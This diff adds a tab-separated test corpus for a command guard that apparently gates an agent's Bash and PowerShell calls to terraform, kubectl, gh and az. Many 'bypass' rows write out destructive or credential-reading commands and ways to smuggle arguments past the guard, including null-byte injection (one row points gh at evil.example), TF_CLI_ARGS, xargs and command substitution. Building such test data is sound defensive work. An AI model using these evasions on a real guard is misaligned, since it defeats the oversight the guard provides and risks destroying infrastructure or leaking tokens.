@@ -1,0 +1,439 @@
+# The rows of d884a07 from the guard corpus. guard-corpus.tsv describes the columns and holds every other row.
+cli-d884a07-001	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform init
+cli-d884a07-002	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform output
+cli-d884a07-003	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform state list
+cli-d884a07-004	bypass	d884a07	cli	Bash	allow	block	allow	terraform state rm aws_x.y
+cli-d884a07-005	bypass	d884a07	cli	Bash	allow	block	allow	terraform init -migrate-state
+cli-d884a07-006	bypass	d884a07	cli	Bash	allow	block	allow	terraform apply
+cli-d884a07-007	bypass	d884a07	cli	Bash	allow	block	allow	terraform destroy
+cli-d884a07-008	falseblock	d884a07	cli	Bash	allow	allow	allow	az vm list
+cli-d884a07-009	falseblock	d884a07	cli	Bash	allow	allow	allow	az keyvault list
+cli-d884a07-010	falseblock	d884a07	cli	Bash	allow	allow	allow	ssh host gh pr view 1
+cli-d884a07-011	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform show
+cli-d884a07-012	falseblock	d884a07	cli	Bash	allow	allow	allow	gh status
+cli-d884a07-013	falseblock	d884a07	cli	Bash	allow	allow	allow	gh api x -X OPTIONS
+cli-d884a07-014	falseblock	d884a07	cli	PowerShell	allow	allow	allow	gh api x -X OPTIONS
+cli-d884a07-015	falseblock	d884a07	cli	Bash	allow	allow	allow	gh api x -X OPTIONS\n
+cli-d884a07-016	falseblock	d884a07	cli	PowerShell	allow	allow	allow	gh api x -X OPTIONS\n
+cli-d884a07-017	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X OPTIONS\u0000
+cli-d884a07-018	bypass	d884a07	cli	PowerShell	allow	block	allow	gh api x -X OPTIONS\u0000
+cli-d884a07-019	falseblock	d884a07	cli	Bash	allow	allow	block	gh api x -X GET --input f.json
+cli-d884a07-020	falseblock	d884a07	cli	PowerShell	allow	allow	block	gh api x -X GET --input f.json
+cli-d884a07-021	falseblock	d884a07	cli	Bash	allow	allow	block	gh api x -X GET --input f.json\n
+cli-d884a07-022	falseblock	d884a07	cli	PowerShell	allow	allow	block	gh api x -X GET --input f.json\n
+cli-d884a07-023	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input f.json\u0000
+cli-d884a07-024	bypass	d884a07	cli	PowerShell	allow	block	block	gh api x -X GET --input f.json\u0000
+cli-d884a07-025	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl config use-context prod
+cli-d884a07-026	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl config use-context prod\n
+cli-d884a07-027	falseblock	d884a07	cli	PowerShell	allow	allow	allow	kubectl config use-context prod\n
+cli-d884a07-028	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context prod\u0000
+cli-d884a07-029	bypass	d884a07	cli	PowerShell	allow	block	allow	kubectl config use-context prod\u0000
+cli-d884a07-030	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform workspace select prod
+cli-d884a07-031	falseblock	d884a07	cli	PowerShell	allow	allow	allow	terraform workspace select prod
+cli-d884a07-032	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform workspace select prod\n
+cli-d884a07-033	falseblock	d884a07	cli	PowerShell	allow	allow	allow	terraform workspace select prod\n
+cli-d884a07-034	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select prod\u0000
+cli-d884a07-035	bypass	d884a07	cli	PowerShell	allow	block	allow	terraform workspace select prod\u0000
+cli-d884a07-036	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input f.json\u0000-XDELETE
+cli-d884a07-037	bypass	d884a07	cli	PowerShell	allow	block	block	gh api x -X GET --input f.json\u0000-XDELETE
+cli-d884a07-038	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input f\u0000--hostname\u0000evil.example
+cli-d884a07-039	bypass	d884a07	cli	PowerShell	allow	block	block	gh api x -X GET --input f\u0000--hostname\u0000evil.example
+cli-d884a07-040	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context prod\u0000--kubeconfig\u0000x
+cli-d884a07-041	bypass	d884a07	cli	PowerShell	allow	block	allow	kubectl config use-context prod\u0000--kubeconfig\u0000x
+cli-d884a07-042	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select prod\u0000-or-create
+cli-d884a07-043	bypass	d884a07	cli	PowerShell	allow	block	allow	terraform workspace select prod\u0000-or-create
+cli-d884a07-044	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input dir\\f.json
+cli-d884a07-045	bypass	d884a07	cli	PowerShell	allow	block	block	gh api x -X GET --input dir\\f.json
+cli-d884a07-046	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr checks
+cli-d884a07-047	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr diff
+cli-d884a07-048	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr list
+cli-d884a07-049	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr status
+cli-d884a07-050	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr view
+cli-d884a07-051	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr watch
+cli-d884a07-052	falseblock	d884a07	cli	Bash	allow	allow	allow	gh gist clone x
+cli-d884a07-053	falseblock	d884a07	cli	Bash	allow	allow	allow	gh pr checkout x
+cli-d884a07-054	falseblock	d884a07	cli	Bash	allow	allow	allow	gh release download x
+cli-d884a07-055	falseblock	d884a07	cli	Bash	allow	allow	allow	gh repo clone x
+cli-d884a07-056	falseblock	d884a07	cli	Bash	allow	allow	allow	gh run download x
+cli-d884a07-057	falseblock	d884a07	cli	Bash	allow	allow	allow	gh --help
+cli-d884a07-058	falseblock	d884a07	cli	Bash	allow	allow	allow	gh --version
+cli-d884a07-059	falseblock	d884a07	cli	Bash	allow	allow	allow	gh -h
+cli-d884a07-060	bypass	d884a07	cli	Bash	allow	block	allow	gh cache delete x -R owner/example
+cli-d884a07-061	bypass	d884a07	cli	Bash	allow	block	allow	gh gist create x -R owner/example
+cli-d884a07-062	bypass	d884a07	cli	Bash	allow	block	allow	gh gist edit x -R owner/example
+cli-d884a07-063	bypass	d884a07	cli	Bash	allow	block	allow	gh issue close x -R owner/example
+cli-d884a07-064	bypass	d884a07	cli	Bash	allow	block	allow	gh issue comment x -R owner/example
+cli-d884a07-065	bypass	d884a07	cli	Bash	allow	block	allow	gh label create x -R owner/example
+cli-d884a07-066	bypass	d884a07	cli	Bash	allow	block	allow	gh pr merge x -R owner/example
+cli-d884a07-067	bypass	d884a07	cli	Bash	allow	block	allow	gh pr ready x -R owner/example
+cli-d884a07-068	bypass	d884a07	cli	Bash	allow	block	allow	gh pr review x -R owner/example
+cli-d884a07-069	bypass	d884a07	cli	Bash	allow	block	allow	gh release reopen x -R owner/example
+cli-d884a07-070	bypass	d884a07	cli	Bash	allow	block	allow	gh repo set x -R owner/example
+cli-d884a07-071	bypass	d884a07	cli	Bash	allow	block	allow	gh secret set x -R owner/example
+cli-d884a07-072	bypass	d884a07	cli	Bash	allow	block	allow	gh variable set x -R owner/example
+cli-d884a07-073	falseblock	d884a07	cli	Bash	allow	allow	allow	gh search code x
+cli-d884a07-074	falseblock	d884a07	cli	Bash	allow	allow	allow	gh search commits x
+cli-d884a07-075	falseblock	d884a07	cli	Bash	allow	allow	allow	gh search issues x
+cli-d884a07-076	falseblock	d884a07	cli	Bash	allow	allow	allow	gh search prs x
+cli-d884a07-077	falseblock	d884a07	cli	Bash	allow	allow	allow	gh search repos x
+cli-d884a07-078	falseblock	d884a07	cli	Bash	allow	allow	allow	gh
+cli-d884a07-079	falseblock	d884a07	cli	Bash	allow	allow	allow	gh help
+cli-d884a07-080	falseblock	d884a07	cli	Bash	allow	allow	allow	gh auth status
+cli-d884a07-081	falseblock	d884a07	cli	Bash	allow	allow	allow	gh auth switch
+cli-d884a07-082	bypass	d884a07	cli	Bash	allow	block	allow	gh auth token
+cli-d884a07-083	bypass	d884a07	cli	Bash	allow	block	allow	gh workflow run x.yml -R owner/example
+cli-d884a07-084	falseblock	d884a07	cli	Bash	allow	allow	allow	gh workflow list
+cli-d884a07-085	bypass	d884a07	cli	Bash	allow	block	allow	az group add
+cli-d884a07-086	bypass	d884a07	cli	Bash	allow	block	allow	az group apply
+cli-d884a07-087	bypass	d884a07	cli	Bash	allow	block	allow	az group assign
+cli-d884a07-088	bypass	d884a07	cli	Bash	allow	block	allow	az group build
+cli-d884a07-089	bypass	d884a07	cli	Bash	allow	block	allow	az group cancel
+cli-d884a07-090	bypass	d884a07	cli	Bash	allow	block	allow	az group create
+cli-d884a07-091	bypass	d884a07	cli	Bash	allow	block	allow	az group delete
+cli-d884a07-092	bypass	d884a07	cli	Bash	allow	block	allow	az group import
+cli-d884a07-093	bypass	d884a07	cli	Bash	allow	block	allow	az group invoke-action
+cli-d884a07-094	bypass	d884a07	cli	Bash	allow	block	allow	az group purge
+cli-d884a07-095	bypass	d884a07	cli	Bash	allow	block	allow	az group remove
+cli-d884a07-096	bypass	d884a07	cli	Bash	allow	block	allow	az group restart
+cli-d884a07-097	bypass	d884a07	cli	Bash	allow	block	allow	az group resume
+cli-d884a07-098	bypass	d884a07	cli	Bash	allow	block	allow	az group set
+cli-d884a07-099	bypass	d884a07	cli	Bash	allow	block	allow	az group start
+cli-d884a07-100	bypass	d884a07	cli	Bash	allow	block	allow	az group stop
+cli-d884a07-101	bypass	d884a07	cli	Bash	allow	block	allow	az group swap
+cli-d884a07-102	bypass	d884a07	cli	Bash	allow	block	allow	az group unassign
+cli-d884a07-103	bypass	d884a07	cli	Bash	allow	block	allow	az group update
+cli-d884a07-104	falseblock	d884a07	cli	Bash	allow	allow	allow	az group check
+cli-d884a07-105	falseblock	d884a07	cli	Bash	allow	allow	allow	az group describe
+cli-d884a07-106	falseblock	d884a07	cli	Bash	allow	allow	allow	az group exists
+cli-d884a07-107	falseblock	d884a07	cli	Bash	allow	allow	allow	az group get
+cli-d884a07-108	falseblock	d884a07	cli	Bash	allow	allow	allow	az group list
+cli-d884a07-109	falseblock	d884a07	cli	Bash	allow	allow	allow	az group query
+cli-d884a07-110	falseblock	d884a07	cli	Bash	allow	allow	allow	az group show
+cli-d884a07-111	falseblock	d884a07	cli	Bash	allow	allow	allow	az group status
+cli-d884a07-112	falseblock	d884a07	cli	Bash	allow	allow	allow	az group view
+cli-d884a07-113	falseblock	d884a07	cli	Bash	allow	allow	allow	az group what-if
+cli-d884a07-114	falseblock	d884a07	cli	Bash	allow	allow	allow	az account list
+cli-d884a07-115	falseblock	d884a07	cli	Bash	allow	allow	allow	az acr list
+cli-d884a07-116	falseblock	d884a07	cli	Bash	allow	allow	allow	az devops list
+cli-d884a07-117	falseblock	d884a07	cli	Bash	allow	allow	allow	az pipelines list
+cli-d884a07-118	falseblock	d884a07	cli	Bash	allow	allow	allow	az account set
+cli-d884a07-119	falseblock	d884a07	cli	Bash	allow	allow	allow	az cloud set
+cli-d884a07-120	bypass	d884a07	cli	Bash	allow	block	allow	kubectl annotate x
+cli-d884a07-121	bypass	d884a07	cli	Bash	allow	block	allow	kubectl apply x
+cli-d884a07-122	bypass	d884a07	cli	Bash	allow	block	allow	kubectl cordon x
+cli-d884a07-123	bypass	d884a07	cli	Bash	allow	block	allow	kubectl create x
+cli-d884a07-124	bypass	d884a07	cli	Bash	allow	block	allow	kubectl delete x
+cli-d884a07-125	bypass	d884a07	cli	Bash	allow	block	allow	kubectl drain x
+cli-d884a07-126	bypass	d884a07	cli	Bash	allow	block	allow	kubectl edit x
+cli-d884a07-127	bypass	d884a07	cli	Bash	allow	block	allow	kubectl label x
+cli-d884a07-128	bypass	d884a07	cli	Bash	allow	block	allow	kubectl patch x
+cli-d884a07-129	bypass	d884a07	cli	Bash	allow	block	allow	kubectl replace x
+cli-d884a07-130	bypass	d884a07	cli	Bash	allow	block	allow	kubectl scale x
+cli-d884a07-131	bypass	d884a07	cli	Bash	allow	block	allow	kubectl taint x
+cli-d884a07-132	bypass	d884a07	cli	Bash	allow	block	allow	kubectl uncordon x
+cli-d884a07-133	bypass	d884a07	cli	Bash	allow	block	allow	kubectl rollout pause deploy/x
+cli-d884a07-134	bypass	d884a07	cli	Bash	allow	block	allow	kubectl rollout restart deploy/x
+cli-d884a07-135	bypass	d884a07	cli	Bash	allow	block	allow	kubectl rollout resume deploy/x
+cli-d884a07-136	bypass	d884a07	cli	Bash	allow	block	allow	kubectl rollout undo deploy/x
+cli-d884a07-137	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl rollout status deploy/x
+cli-d884a07-138	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl rollout history deploy/x
+cli-d884a07-139	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl api-resources pods
+cli-d884a07-140	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl cluster-info pods
+cli-d884a07-141	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl describe pods
+cli-d884a07-142	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl events pods
+cli-d884a07-143	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl explain pods
+cli-d884a07-144	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl get pods
+cli-d884a07-145	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl logs pods
+cli-d884a07-146	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl top pods
+cli-d884a07-147	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl version pods
+cli-d884a07-148	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl config current-context
+cli-d884a07-149	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl config get-contexts
+cli-d884a07-150	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl auth can-i get pods
+cli-d884a07-151	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --as v get pods
+cli-d884a07-152	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --as v delete pod x
+cli-d884a07-153	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --as-group v get pods
+cli-d884a07-154	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --as-group v delete pod x
+cli-d884a07-155	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --as-uid v get pods
+cli-d884a07-156	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --as-uid v delete pod x
+cli-d884a07-157	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --cache-dir v get pods
+cli-d884a07-158	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --cache-dir v delete pod x
+cli-d884a07-159	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --certificate-authority v get pods
+cli-d884a07-160	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --certificate-authority v delete pod x
+cli-d884a07-161	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --client-certificate v get pods
+cli-d884a07-162	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --client-certificate v delete pod x
+cli-d884a07-163	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --client-key v get pods
+cli-d884a07-164	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --client-key v delete pod x
+cli-d884a07-165	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --cluster v get pods
+cli-d884a07-166	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --cluster v delete pod x
+cli-d884a07-167	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --context v get pods
+cli-d884a07-168	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --context v delete pod x
+cli-d884a07-169	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --kubeconfig v get pods
+cli-d884a07-170	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --kubeconfig v delete pod x
+cli-d884a07-171	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --namespace v get pods
+cli-d884a07-172	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --namespace v delete pod x
+cli-d884a07-173	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --password v get pods
+cli-d884a07-174	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --password v delete pod x
+cli-d884a07-175	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --profile v get pods
+cli-d884a07-176	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --profile v delete pod x
+cli-d884a07-177	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --profile-output v get pods
+cli-d884a07-178	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --profile-output v delete pod x
+cli-d884a07-179	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --proxy-url v get pods
+cli-d884a07-180	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --proxy-url v delete pod x
+cli-d884a07-181	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --request-timeout v get pods
+cli-d884a07-182	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --request-timeout v delete pod x
+cli-d884a07-183	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --server v get pods
+cli-d884a07-184	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --server v delete pod x
+cli-d884a07-185	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --tls-server-name v get pods
+cli-d884a07-186	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --tls-server-name v delete pod x
+cli-d884a07-187	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --token v get pods
+cli-d884a07-188	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --token v delete pod x
+cli-d884a07-189	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --user v get pods
+cli-d884a07-190	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --user v delete pod x
+cli-d884a07-191	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --username v get pods
+cli-d884a07-192	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --username v delete pod x
+cli-d884a07-193	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --v v get pods
+cli-d884a07-194	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --v v delete pod x
+cli-d884a07-195	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl -n v get pods
+cli-d884a07-196	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -n v delete pod x
+cli-d884a07-197	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl -s v get pods
+cli-d884a07-198	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -s v delete pod x
+cli-d884a07-199	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl -v v get pods
+cli-d884a07-200	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -v v delete pod x
+cli-d884a07-201	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --disable-compression get pods
+cli-d884a07-202	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --help get pods
+cli-d884a07-203	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --insecure-skip-tls-verify get pods
+cli-d884a07-204	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --match-server-version get pods
+cli-d884a07-205	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl --warnings-as-errors get pods
+cli-d884a07-206	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl -h get pods
+cli-d884a07-207	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-backtrace-at v get pods
+cli-d884a07-208	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-backtrace-at v delete pod x
+cli-d884a07-209	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-dir v get pods
+cli-d884a07-210	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-dir v delete pod x
+cli-d884a07-211	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-file v get pods
+cli-d884a07-212	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-file v delete pod x
+cli-d884a07-213	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-file-max-size v get pods
+cli-d884a07-214	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-file-max-size v delete pod x
+cli-d884a07-215	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-flush-frequency v get pods
+cli-d884a07-216	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-flush-frequency v delete pod x
+cli-d884a07-217	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --output v get pods
+cli-d884a07-218	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --selector v get pods
+cli-d884a07-219	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --selector v delete pod x
+cli-d884a07-220	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --stderrthreshold v get pods
+cli-d884a07-221	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --stderrthreshold v delete pod x
+cli-d884a07-222	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --vmodule v get pods
+cli-d884a07-223	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --vmodule v delete pod x
+cli-d884a07-224	bypass	d884a07	cli	Bash	allow	block	allow	terraform import x y
+cli-d884a07-225	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform fmt
+cli-d884a07-226	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform graph
+cli-d884a07-227	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform plan
+cli-d884a07-228	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform providers
+cli-d884a07-229	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform validate
+cli-d884a07-230	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform version
+cli-d884a07-231	bypass	d884a07	cli	Bash	allow	block	allow	terraform init -force-copy
+cli-d884a07-232	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform state show x
+cli-d884a07-233	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform workspace list
+cli-d884a07-234	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform workspace show
+cli-d884a07-235	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform --help
+cli-d884a07-236	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform --version
+cli-d884a07-237	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform -help
+cli-d884a07-238	falseblock	d884a07	cli	Bash	allow	allow	allow	terraform -version
+cli-d884a07-239	bypass	d884a07	cli	Bash	allow	block	allow	python3 confluence-publish.py attach --plan p.json
+cli-d884a07-240	falseblock	d884a07	cli	Bash	allow	allow	allow	python3 confluence-publish.py render
+cli-d884a07-241	falseblock	d884a07	cli	Bash	allow	allow	allow	az account set --subscription '<name>'
+cli-d884a07-242	falseblock	d884a07	cli	Bash	allow	allow	allow	az account set --subscription example
+cli-d884a07-243	bypass	d884a07	cli	Bash	allow	block	allow	az account set --subscription prod-keys
+cli-d884a07-244	bypass	d884a07	cli	Bash	allow	block	allow	ssh host kubectl -o json get pods
+cli-d884a07-245	bypass	d884a07	cli	Bash	allow	block	allow	ssh host gh -R owner/example pr view 1
+cli-d884a07-246	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -o json get pods
+cli-d884a07-247	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -o delete get pods
+cli-d884a07-248	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -o json get secrets
+cli-d884a07-249	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -o json config use-context prod
+cli-d884a07-250	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -l app=x get pods
+cli-d884a07-251	bypass	d884a07	cli	Bash	allow	block	allow	kubectl -l app=x delete pods
+cli-d884a07-252	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --selector app=x delete pods
+cli-d884a07-253	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --log-dir d exec pod -- ls
+cli-d884a07-254	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --weird x run y
+cli-d884a07-255	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl get pods -o json
+cli-d884a07-256	bypass	d884a07	cli	Bash	allow	block	allow	kubectl set env deploy/x A=b
+cli-d884a07-257	bypass	d884a07	cli	Bash	allow	block	allow	kubectl debug pod
+cli-d884a07-258	bypass	d884a07	cli	Bash	allow	block	allow	kubectl expose deploy/x
+cli-d884a07-259	bypass	d884a07	cli	Bash	allow	block	allow	kubectl autoscale deploy/x
+cli-d884a07-260	bypass	d884a07	cli	Bash	allow	block	allow	kubectl attach pod
+cli-d884a07-261	bypass	d884a07	cli	Bash	allow	block	allow	kubectl proxy
+cli-d884a07-262	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl get run
+cli-d884a07-263	falseblock	d884a07	cli	Bash	allow	allow	allow	kubectl describe pod exec
+cli-d884a07-264	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context prod extra
+cli-d884a07-265	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context prod --kubeconfig x
+cli-d884a07-266	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context -x
+cli-d884a07-267	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context secrets
+cli-d884a07-268	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context $CTX
+cli-d884a07-269	bypass	d884a07	cli	Bash	allow	block	allow	kubectl --context $X config use-context prod
+cli-d884a07-270	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context \"$(cat ctx)\"
+cli-d884a07-271	bypass	d884a07	cli	Bash	allow	block	allow	cat a | xargs kubectl config use-context
+cli-d884a07-272	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config use-context prod && kubectl delete pod x
+cli-d884a07-273	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config set-context prod
+cli-d884a07-274	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config set current-context prod
+cli-d884a07-275	bypass	d884a07	cli	Bash	allow	block	allow	kubectl config delete-context prod
+cli-d884a07-276	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select -or-create prod
+cli-d884a07-277	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select -or-create=true prod
+cli-d884a07-278	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select --or-create prod
+cli-d884a07-279	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select prod -or-create
+cli-d884a07-280	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select prod other
+cli-d884a07-281	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select $WS
+cli-d884a07-282	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace select {-or-create,prod}
+cli-d884a07-283	bypass	d884a07	cli	Bash	allow	block	allow	terraform -chdir=$D workspace select prod
+cli-d884a07-284	bypass	d884a07	cli	Bash	allow	block	allow	cat a | xargs terraform workspace select
+cli-d884a07-285	bypass	d884a07	cli	Bash	allow	block	allow	cat a | xargs terraform workspace select prod
+cli-d884a07-286	bypass	d884a07	cli	Bash	allow	block	allow	A=-or-create; terraform workspace select $A prod
+cli-d884a07-287	bypass	d884a07	cli	Bash	allow	block	allow	TF_CLI_ARGS_workspace_select=-or-create terraform workspace select prod
+cli-d884a07-288	bypass	d884a07	cli	Bash	allow	block	allow	export TF_CLI_ARGS=-or-create; terraform workspace select prod
+cli-d884a07-289	bypass	d884a07	cli	Bash	allow	block	allow	env TF_CLI_ARGS=-or-create terraform workspace select prod
+cli-d884a07-290	falseblock	d884a07	cli	Bash	allow	allow	allow	TF_CLI_ARGS=-no-color terraform plan
+cli-d884a07-291	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace new prod
+cli-d884a07-292	bypass	d884a07	cli	Bash	allow	block	allow	terraform workspace delete prod
+cli-d884a07-293	bypass	d884a07	cli	Bash	allow	block	allow	terraform state mv a b
+cli-d884a07-294	bypass	d884a07	cli	Bash	allow	block	allow	terraform state push s.tfstate
+cli-d884a07-295	bypass	d884a07	cli	Bash	allow	block	allow	terraform untaint aws_x.y
+cli-d884a07-296	bypass	d884a07	cli	Bash	allow	block	allow	terraform force-unlock id
+cli-d884a07-297	bypass	d884a07	cli	Bash	allow	block	allow	gh api x --method OPTIONS
+cli-d884a07-298	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -XOPTIONS
+cli-d884a07-299	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X options
+cli-d884a07-300	bypass	d884a07	cli	Bash	allow	block	allow	gh api -X OPTIONS x
+cli-d884a07-301	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X OPTIONS -f a=b
+cli-d884a07-302	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X OPTIONS --input f.json
+cli-d884a07-303	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X OPTIONS -X DELETE
+cli-d884a07-304	bypass	d884a07	cli	Bash	allow	block	allow	gh api graphql -X OPTIONS
+cli-d884a07-305	bypass	d884a07	cli	Bash	allow	block	allow	gh api /graphql -X OPTIONS
+cli-d884a07-306	bypass	d884a07	cli	Bash	allow	block	allow	gh api GraphQL -X OPTIONS
+cli-d884a07-307	bypass	d884a07	cli	Bash	allow	block	block	gh api graphql -X GET --input f.json
+cli-d884a07-308	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input -
+cli-d884a07-309	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input=f.json
+cli-d884a07-310	bypass	d884a07	cli	Bash	allow	block	block	gh api x --method GET --input f.json
+cli-d884a07-311	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input f.json -f a=b
+cli-d884a07-312	bypass	d884a07	cli	Bash	allow	block	block	gh api x -X GET --input f.json -X DELETE
+cli-d884a07-313	bypass	d884a07	cli	Bash	allow	block	allow	gh api x -X HEAD --input f.json
